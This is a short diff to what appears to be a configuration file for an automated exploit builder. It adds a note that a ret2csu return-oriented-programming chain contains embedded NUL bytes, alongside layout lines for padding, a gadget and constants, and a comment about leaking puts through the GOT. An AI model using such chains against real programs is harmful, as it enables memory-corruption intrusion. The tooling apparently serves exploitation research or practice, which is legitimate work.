@@ -55,6 +55,9 @@ priors_provenance:
 # consts to got_addr:puts and end the chain on a leak:main instead.
 build:
   technique: ret2csu_v2
+  # declared payload property: the chain carries several 64-bit words -
+  # embedded NUL bytes (unbuildable through a strcpy-family sink).
+  properties: [embedded_nul]
   layout:
     - [padding, measured_offset]
     - [chain, "gadget:csu_popper", "const:0", "const:1", "const:6295112",
